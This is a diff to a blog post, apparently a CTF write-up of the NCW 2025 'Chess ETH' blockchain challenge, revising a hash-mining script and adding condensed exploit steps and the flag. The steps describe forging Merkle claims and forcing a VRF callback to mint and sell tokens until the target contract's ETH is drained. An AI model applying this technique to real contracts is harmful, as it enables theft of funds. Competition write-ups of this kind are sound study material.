@@ -13,8 +13,8 @@ readingTime: '17 min'
 ---
 ## NCW 2025 - Blockchain Writeup
 
-<img src="/images/ncw-2025-firstblood-1.png" alt="NCW 2025 first blood - Warmup and Checker ETH" />
 <img src="/images/ncw-2025-firstblood-2.png" alt="NCW 2025 first blood - Chess ETH" />
+<img src="/images/ncw-2025-firstblood-1.png" alt="NCW 2025 first blood - Warmup and Checker ETH" />
 
 It has been 3 months, but in November my team **hengker cupu** and I played NCW 2025. We got first blood on all 3 blockchain challenges and were the only team to solve the final challenge, **Chess ETH**.
 
@@ -478,41 +478,40 @@ Off-chain goals:
 3. Find/iterate `h2 > h1` and maximize useful `fakeAmt = uint16(h2)` signal.
 4. Feed mined constants (`pw1`, `a1`) into the on-chain batch exploiter.
 
-I used this script pattern (`chess-eth/offchain/cracker-optimize.js`) to mine cheap `h1`:
+Here is off-chain script (`cracker.js`) to mine a specific collision where the leaf amount is 0:
 
 ```javascript
 const { ethers } = require("ethers");
 
 async function main() {
-  while (true) {
-    const _pw = ethers.randomBytes(4);
-    const packed = ethers.solidityPacked(
-      ["uint24", "bytes", "uint16"],
-      [4, _pw, 0] // force low cost
-    );
-    const hash = ethers.keccak256(packed);
-    if (hash.startsWith("0x00003b")) {
-      console.log(`bytes constant pw1 = hex"${ethers.hexlify(_pw).slice(2)}";`);
-      console.log("uint16 constant a1 = 0;");
-      break;
+    let attempts = 0;
+    while (true) {
+        attempts++;
+        const _pw = ethers.randomBytes(4); 
+        // Hardcode Amount to 0 to ensure zero cost
+        const packed = ethers.solidityPacked(["uint24", "bytes", "uint16"], [4, _pw, 0]);
+        const hash = ethers.keccak256(packed);
+
+        if (hash.startsWith("0x00003b")) { // Check for 59-byte length prefix
+            console.log(`Found CHEAP h1! pw1: ${ethers.hexlify(_pw)}`);
+            break;
+        }
     }
-  }
 }
 
 main();
 ```
 
-For VRF in your actual solve flow, no separate listener is required:
+output:
+
+```text
+Found CHEAP h1! pw1: 0xabab6413
+```
+
+For VRF in the actual solve flow, no separate listener is required:
 1. Call `registerVIP(guess)` from the solver.
 2. Parse `requestId` from emitted logs (`vm.recordLogs()` + `_extractRequestId()`).
 3. Call `fulfillRandomWordsWithOverride(requestId, target, [guess])` directly in the same solver flow.
-
-Minimal run examples:
-
-```bash
-npm i
-node cracker-optimize.js
-```
 
 The attack flow in scripts:
 1. Ensure token is launched (`setup.launch()` if needed)
@@ -520,6 +519,16 @@ The attack flow in scripts:
 3. Trigger `registerVIP(guess)` and force VRF callback
 4. Create crafted airdrops + forged leaf claims in batches
 5. Sell minted CHESS into ETH until `TARGET.balance == 0`
+
+Exploit steps (condensed):
+1. Use `Exploiter` to batch operations and reduce per-claim overhead.
+2. Pump reserves above 100 ETH and force-fulfill VRF to obtain VIP status.
+3. In each batch:
+   - create an airdrop with 4 leaves where `leaf1` is mined cheap `h1` and `leaf2` is dynamic.
+   - compute `node1 = keccak(h1, h2)`.
+   - reconstruct a 59-byte fake password from raw bytes of `h1 || h2`.
+   - claim using `proof=[node2]` so `node1` is accepted as a leaf.
+4. Mint CHESS using forged claims, then sell to drain target ETH.
 
 Full solver used (`SolveChessEth.s.sol`):
 
@@ -746,6 +755,11 @@ forge script SolveChessEth.s.sol:SolveChessEth \
   --private-key $PRIVKEY \
   --broadcast -vvvvv
 ```
+
+FLAG:
+<div style={{ maxWidth: '100%', overflowWrap: 'anywhere', wordBreak: 'break-word' }}>
+  <code>{'NCW{Saya_meminta_maaf_kepada_aseng_atas_membuat_chall_blockchain_stegano_chess_saat_regen_petir_2025}'}</code>
+</div>
 
 ## Lessons Learned
 
